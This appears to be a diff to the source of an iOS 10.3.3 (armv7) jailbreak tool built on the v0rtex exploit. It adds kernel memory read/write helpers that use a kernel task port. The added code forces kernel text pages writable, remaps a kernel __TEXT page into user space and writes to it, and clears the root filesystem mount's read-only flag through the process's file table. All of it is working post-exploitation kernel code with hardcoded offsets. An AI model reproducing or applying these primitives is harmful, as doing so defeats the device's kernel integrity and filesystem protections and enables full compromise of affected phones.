@@ -15,10 +15,12 @@
 #import "offsets.h"
 
 extern char **environ;
+extern kptr_t g_v0_self_proc;
 extern int extract_tgz(const char *archive, const char *dst);
 extern kern_return_t mach_vm_read_overwrite(vm_map_t, mach_vm_address_t, mach_vm_size_t, mach_vm_address_t, mach_vm_size_t*);
 extern kern_return_t mach_vm_write(vm_map_t, mach_vm_address_t, vm_offset_t, mach_msg_type_number_t);
 extern kern_return_t mach_vm_protect(vm_map_t, mach_vm_address_t, mach_vm_size_t, boolean_t, vm_prot_t);
+extern kern_return_t mach_vm_remap(vm_map_t, mach_vm_address_t *, mach_vm_size_t, mach_vm_offset_t, int, vm_map_t, mach_vm_address_t, boolean_t, vm_prot_t *, vm_prot_t *, vm_inherit_t);
 
 struct item { const char *name; const char *sha256; };
 static struct item items[] = {
@@ -35,6 +37,7 @@ static struct item items[] = {
 static unsigned char *g_data;
 static unsigned g_len;
 static int g_prot_test;
+static int g_prot_mode;
 
 static const char *STAGE0_NAME = "__stage0.tar";
 static const char *PROCYON_NAME = "__procyon.tar";
@@ -121,12 +124,17 @@ static int kread32(task_t tfp0, kptr_t kbase, uint32_t pa, uint32_t *out)
    clean error: the store faults in the kernel and panics (observed at
    mount_patch+1, far=0x...30e3).  Make the page writable first; if that
    fails, do not write. */
-static int kprotect(task_t tfp0, kptr_t kbase, uint32_t pa, unsigned n, vm_prot_t prot)
+static int kprotect_ex(task_t tfp0, kptr_t kbase, uint32_t pa, unsigned n,
+                       vm_prot_t prot, boolean_t maximum)
 {
     mach_vm_address_t lo = kva_of(kbase, pa) & ~0xfffu;
     mach_vm_address_t hi = (kva_of(kbase, pa) + n + 0xfffu) & ~0xfffu;
-    kern_return_t kr = mach_vm_protect(tfp0, lo, hi - lo, FALSE, prot);
+    kern_return_t kr = mach_vm_protect(tfp0, lo, hi - lo, maximum, prot);
     return kr == KERN_SUCCESS ? 0 : -1;
+}
+static int kprotect(task_t tfp0, kptr_t kbase, uint32_t pa, unsigned n, vm_prot_t prot)
+{
+    return kprotect_ex(tfp0, kbase, pa, n, prot, FALSE);
 }
 
 static int kwrite_buf(task_t tfp0, kptr_t kbase, uint32_t pa, const void *buf, unsigned n)
@@ -144,6 +152,39 @@ static int kwrite16(task_t tfp0, kptr_t kbase, uint32_t pa, uint16_t v)
 { return kwrite_buf(tfp0, kbase, pa, &v, 2); }
 static int kwrite32(task_t tfp0, kptr_t kbase, uint32_t pa, uint32_t v)
 { return kwrite_buf(tfp0, kbase, pa, &v, 4); }
+
+/* Runtime kernel VA (already slid) read/write. */
+static int kvread32(task_t tfp0, kptr_t va, uint32_t *out)
+{
+    mach_vm_size_t got = 0;
+    kern_return_t kr = mach_vm_read_overwrite(tfp0, (mach_vm_address_t)va, 4,
+                                              (mach_vm_address_t)out, &got);
+    return (kr == KERN_SUCCESS && got == 4) ? 0 : -1;
+}
+static int kvwrite32(task_t tfp0, kptr_t va, uint32_t v)
+{
+    kern_return_t kr = mach_vm_write(tfp0, (mach_vm_address_t)va, (vm_offset_t)&v, 4);
+    return kr == KERN_SUCCESS ? 0 : -1;
+}
+
+/* Root mount via our own proc: open("/") -> filedesc -> vnode -> v_mount.
+   Offsets are procyon's for this kernel (10.3.3 / armv7). */
+static kptr_t root_mount_addr(task_t tfp0)
+{
+    if (!g_v0_self_proc) return 0;
+    chdir("/");
+    int fd = open("/", O_RDONLY);
+    if (fd < 0) return 0;
+    uint32_t p_fd = 0, ofiles = 0, fproc = 0, fglob = 0, vnode = 0, vmount = 0;
+    int ok = kvread32(tfp0, g_v0_self_proc + 0x9c, &p_fd) == 0 && p_fd &&
+             kvread32(tfp0, p_fd + 0x0, &ofiles) == 0 && ofiles &&
+             kvread32(tfp0, ofiles + (uint32_t)fd * 4, &fproc) == 0 && fproc &&
+             kvread32(tfp0, fproc + 0x8, &fglob) == 0 && fglob &&
+             kvread32(tfp0, fglob + 0x28, &vnode) == 0 && vnode &&
+             kvread32(tfp0, vnode + 0x84, &vmount) == 0 && vmount;
+    close(fd);
+    return ok ? (kptr_t)vmount : 0;
+}
 
 
 
@@ -281,15 +322,70 @@ static kern_return_t v0_cb(task_t tfp0, kptr_t kbase, void *data)
     NSLog(@"TESSERA-CB tfp0=0x%x kbase=0x%x kr=%d magic=0x%x uid=%d euid=%d payload=%u",
           (unsigned)tfp0, (unsigned)kbase, (int)kr, magic, getuid(), geteuid(), g_len);
 
-    if (g_prot_test) {
+    if (g_prot_test && g_prot_mode != 3) {
         uint32_t before = 0, after = 0;
         kread32(tfp0, kbase, P_MOUNT_PATCH, &before);
-        int p = kprotect(tfp0, kbase, P_MOUNT_PATCH, 4,
-                         VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE);
-        int w = kwrite8(tfp0, kbase, P_MOUNT_PATCH + 1, 0xe0);
-        kread32(tfp0, kbase, P_MOUNT_PATCH, &after);
-        NSLog(@"TESSERA-PROTTEST prot=%d write=%d before=0x%08x after=0x%08x",
-              p, w, (unsigned)before, (unsigned)after);
+        vm_prot_t rwx = VM_PROT_READ | VM_PROT_WRITE | VM_PROT_EXECUTE;
+        int p1 = kprotect_ex(tfp0, kbase, P_MOUNT_PATCH, 4, rwx, FALSE);
+        NSLog(@"TESSERA-PROTTEST p1=%d", p1);
+        int p2 = kprotect_ex(tfp0, kbase, P_MOUNT_PATCH, 4, rwx, TRUE);
+        NSLog(@"TESSERA-PROTTEST p2=%d", p2);
+        int p3 = kprotect_ex(tfp0, kbase, P_MOUNT_PATCH, 4, rwx, FALSE);
+        NSLog(@"TESSERA-PROTTEST p3=%d", p3);
+        if (g_prot_test == 1) {
+            int w = -1;
+            if (p3 == 0) w = kwrite8(tfp0, kbase, P_MOUNT_PATCH + 1, 0xe0);
+            kread32(tfp0, kbase, P_MOUNT_PATCH, &after);
+            NSLog(@"TESSERA-PROTTEST write=%d before=0x%08x after=0x%08x",
+                  w, (unsigned)before, (unsigned)after);
+        } else {
+            /* Write a harmless __TEXT byte: the uname version string at
+               0x8039142c, which is never executed.  Read back through the
+               kernel to prove the alias reaches the same physical page. */
+            const uint32_t VER = 0x8039142cu;
+            uint32_t vbefore = 0, vafter = 0;
+            kread32(tfp0, kbase, VER, &vbefore);
+            NSLog(@"TESSERA-REMAP pre vbefore=0x%08x", (unsigned)vbefore);
+            mach_vm_address_t raddr = 0;
+            vm_prot_t cur = VM_PROT_READ | VM_PROT_WRITE, mx = cur;
+            uint32_t pva = kva_of(kbase, VER) & ~0xfffu;
+            kern_return_t rr = mach_vm_remap(mach_task_self(), &raddr, 0x1000, 0,
+                                             VM_FLAGS_ANYWHERE, tfp0, pva, FALSE,
+                                             &cur, &mx, VM_INHERIT_NONE);
+            int wrote = -1;
+            if (rr == KERN_SUCCESS && raddr) {
+                volatile unsigned char *q = (volatile unsigned char *)raddr +
+                                            (kva_of(kbase, VER) & 0xfff);
+                *q = 'X';
+                wrote = 0;
+            }
+            kread32(tfp0, kbase, VER, &vafter);
+            NSLog(@"TESSERA-REMAP rr=%d addr=0x%x cur=%d wrote=%d before=0x%08x after=0x%08x",
+                  (int)rr, (unsigned)raddr, (int)cur, wrote,
+                  (unsigned)vbefore, (unsigned)vafter);
+            if (wrote == 0) {
+                volatile unsigned char *q = (volatile unsigned char *)raddr +
+                                            (kva_of(kbase, VER) & 0xfff);
+                *q = 'D';
+                kread32(tfp0, kbase, VER, &vafter);
+                NSLog(@"TESSERA-REMAP restored=0x%08x", (unsigned)vafter);
+            }
+        }
+        return KERN_SUCCESS;
+    }
+
+    if (g_prot_mode == 3) {
+        kptr_t mnt = root_mount_addr(tfp0);
+        uint32_t fl = 0, fl2 = 0;
+        int e1 = mnt ? kvread32(tfp0, mnt + 0x38, &fl) : -1;
+        NSLog(@"TESSERA-ROTEST mnt=0x%x selfproc=0x%x read=%d flags=0x%08x",
+              (unsigned)mnt, (unsigned)g_v0_self_proc, e1, (unsigned)fl);
+        int w = mnt ? kvwrite32(tfp0, mnt + 0x38, fl & ~0x4000u) : -1;
+        int e2 = mnt ? kvread32(tfp0, mnt + 0x38, &fl2) : -1;
+        NSLog(@"TESSERA-ROTEST clear w=%d read=%d flags=0x%08x", w, e2, (unsigned)fl2);
+        int w2 = mnt ? kvwrite32(tfp0, mnt + 0x38, fl) : -1;
+        int e3 = mnt ? kvread32(tfp0, mnt + 0x38, &fl2) : -1;
+        NSLog(@"TESSERA-ROTEST restore w=%d read=%d flags=0x%08x", w2, e3, (unsigned)fl2);
         return KERN_SUCCESS;
     }
 
@@ -433,7 +529,21 @@ int run_v0rtex_payload(unsigned char *data, unsigned len)
 __attribute__((visibility("default")))
 int tessera_prot_test(void)
 {
-    g_prot_test = 1;
+    g_prot_test = 1; g_prot_mode = 1;
+    return run_v0rtex_payload(0, 0);
+}
+
+__attribute__((visibility("default")))
+int tessera_remap_test(void)
+{
+    g_prot_test = 2; g_prot_mode = 2;
+    return run_v0rtex_payload(0, 0);
+}
+
+__attribute__((visibility("default")))
+int tessera_rotest(void)
+{
+    g_prot_mode = 3;
     return run_v0rtex_payload(0, 0);
 }
 
